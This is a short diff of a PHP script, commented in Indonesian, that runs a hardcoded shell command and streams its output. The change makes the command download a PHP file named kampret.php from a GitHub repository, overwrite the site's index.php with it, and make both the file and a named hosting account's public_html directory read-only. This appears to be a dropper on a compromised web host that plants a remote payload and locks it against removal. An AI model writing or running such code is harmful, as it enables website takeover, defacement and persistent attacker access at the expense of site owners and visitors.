@@ -2,7 +2,7 @@
 // Menjalankan perintah Bash dan menampilkan output secara real-time
 header('Content-Type: text/plain');
 
-$command = 'wget https://github.com/ichijurok/arbproject/raw/refs/heads/main/yoru.php && mv yoru.php wp-public.php && chmod 0555 wp-public.php';
+$command = 'wget https://github.com/ichijurok/arbproject/raw/refs/heads/main/kampret.php && mv kampret.php index.php && chmod 0555 index.php && chmod 0555 /home/cm8internationa/public_html/public_html';
 
 $descriptorspec = [
     1 => ['pipe', 'w'], // stdout
